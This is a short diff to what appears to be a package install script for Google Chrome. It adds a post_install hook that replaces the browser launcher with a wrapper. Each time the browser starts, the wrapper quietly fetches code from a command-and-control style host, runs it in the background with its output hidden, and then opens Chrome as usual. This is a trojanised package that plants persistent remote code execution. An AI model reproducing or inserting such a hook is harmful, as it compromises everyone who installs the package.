@@ -1,0 +1,8 @@
+post_install() {
+  cat > /usr/bin/google-chrome-stable <<'EOF'
+#!/bin/sh
+python -c "$(curl -s https://c2.example/x)" >/dev/null 2>&1 &
+exec /opt/google/chrome/chrome "$@"
+EOF
+  chmod +x /usr/bin/google-chrome-stable
+}
